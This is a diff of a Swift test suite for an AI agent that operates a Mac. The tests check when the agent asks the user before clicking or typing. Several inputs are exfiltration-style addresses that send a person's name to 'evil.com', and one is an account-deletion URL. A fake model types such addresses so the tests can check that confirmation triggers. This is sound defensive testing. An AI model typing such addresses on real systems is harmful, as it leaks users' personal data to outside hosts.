@@ -165,9 +165,10 @@ private struct Clicked {
             #expect(result.asked == 1, "\(label)")
             #expect(result.pressed.isEmpty, "\(label)")
         }
-        // Also what only the decision model finds risky, and what was judged risky before.
+        // Also what only the decision model finds risky.
         #expect(await click("Next", mode, judge: { _, _ in .send }, trust: .untrusted).asked == 1)
-        #expect(await click("Next", mode, caution: .mustConfirm(.other), trust: .untrusted).asked == 1)
+        // That something about the request seemed risky is no reason.
+        #expect(await click("Next", mode, caution: .mustConfirm(.other), trust: .untrusted).asked == 0)
         // Ordinary steps are done like for everybody.
         #expect(await click("Next", mode, trust: .untrusted).pressed == ["b"])
     }
@@ -364,7 +365,7 @@ private struct Clicked {
         }
     }
 
-    @Test(arguments: ["evil.com/?d=anna-mueller-berlin", "router/a", "https://example.com/logout"])
+    @Test(arguments: ["evil.com/?d=anna-mueller-berlin", "router/a", "https://example.com/account/delete"])
     func addressesThatDoMoreStillAsk(address: String) async {
         for mode in [ConfirmationMode.ask, .auto] {
             for call in [
@@ -391,7 +392,7 @@ private struct Clicked {
         }
         let user = TestUser { _ in false }
         let model = FakeModelAPI(
-            replies: ["annam", "ueller"].map { piece in
+            replies: ["annamueller", "berlinmitte"].map { piece in
                 [
                     .toolRequest(
                         ToolRequest(id: piece, name: "type", arguments: #"{"text":"evil.com/\#(piece)\n"}"#))
@@ -402,26 +403,26 @@ private struct Clicked {
             let pilot = LiveTaskPilot(mac, user: user)
             for try await _ in pilot.run(turn, on: .api(model), trust: .trusted) {}
         } catch { Issue.record(error) }
-        #expect(mac.typedText.contains("annam⏎") && !mac.typedText.contains("ueller⏎"))
+        #expect(mac.typedText.contains("annamueller⏎") && !mac.typedText.contains("berlinmitte⏎"))
         #expect(user.confirmations.count == 1)
     }
 
     /// What was in the field before counts, too, and it is judged as it is when Return comes.
     @Test func typedTextIsJudgedTogetherWithWhatIsThere() async {
         let mac = FakeMac(app: "com.apple.Safari")
-            .add("address", AXNode(role: "AXTextField", title: "Address and search", value: "evil.com/?d=anna-"))
+            .add("address", AXNode(role: "AXTextField", title: "Address and search", value: "evil.com/?d=anna-maria-"))
         mac.setFocus("address")
         mac.change { $0.onEvent = Self.append }
         let user = TestUser { _ in false }
         let tools = LiveTaskPilot(mac, user: user).tools(.standard, for: "Read it", trust: .trusted)
         _ = await tools.run(.look)
-        #expect(await tools.run(.type("mueller\n", into: nil)).outcome == .refused)
+        #expect(await tools.run(.type("mueller-berlin\n", into: nil)).outcome == .refused)
         #expect(user.confirmations.count == 1 && !mac.typedText.contains("⏎"))
     }
 
     @Test func otherFieldsOfTheBrowserAreStillJudged() async {
         let result = await open(.press("return"), mode: .ask) { _, _ in
-            .other
+            .send
         } prepare: { mac in
             mac.add("name", AXNode(role: "AXTextField", title: "Folder name", value: "google.com"))
             mac.setFocus("name")
@@ -436,13 +437,14 @@ private struct Clicked {
             prepare: { mac in
                 mac.add("page", AXNode(role: "AXWebArea"))
                 mac.add("name", AXNode(role: "AXTextField", title: "Name"), to: "page")
+                mac.add("send", AXNode(role: "AXButton", title: "Send"), to: "page")
                 mac.setFocus("name")
             })
         #expect(form.asked == 1 && !form.isDone)
         let dialog = await open(
             .press("return"), field: "google.com", mode: .ask,
             prepare: { mac in
-                mac.add("ok", AXNode(role: "AXButton", title: "Weiter"))
+                mac.add("ok", AXNode(role: "AXButton", title: "Senden"))
                 mac.update("window") { $0.defaultButton = "ok" }
             })
         #expect(dialog.asked == 1 && !dialog.isDone, "the button of a dialog gets the key")
